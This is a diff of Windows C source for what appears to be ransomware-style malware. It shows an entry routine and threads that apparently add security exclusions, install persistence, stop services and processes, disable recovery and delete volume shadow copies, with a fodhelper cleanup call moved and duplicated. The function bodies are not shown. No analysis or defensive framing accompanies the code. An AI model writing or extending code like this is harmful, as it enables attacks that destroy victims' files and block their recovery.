@@ -843,7 +843,7 @@ static void _def_excl(void) {
 static void _def_excl(void);
 static DWORD WINAPI _excl_thread(LPVOID) { _def_excl(); _mk("EXCL"); return 0; }
 void _install_persistence(void);
-static DWORD WINAPI _pers_thread(LPVOID) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); _mk("PERS"); return 0; }
+static DWORD WINAPI _pers_thread(LPVOID) { _mem_initialize(); _install_persistence(); _mk("PERS"); return 0; }
 static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); _stop_services(); _mk("SVC"); return 0; }
 void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } if (!debug_mode && _is_injected()) debug_mode = 1; _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); 
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na); _mk("ARGV");
@@ -1040,7 +1040,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
                 _que_push(&que_f[i % g_npools], 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
-            _stop_processes(); _mk("PROC"); _kill_recovery(); _mk("REC"); _remove_shadows(); _mk("VSS");
+            _stop_processes(); _mk("PROC"); _kill_recovery(); _mk("REC"); _fodhelper_clean(); _fodhelper_clean(); _remove_shadows(); _mk("VSS");
             if (g_qfreq) {
                 LARGE_INTEGER t1; QueryPerformanceCounter(&t1);
                 LONGLONG wallms = (t1.QuadPart - g_t0) * 1000 / g_qfreq;
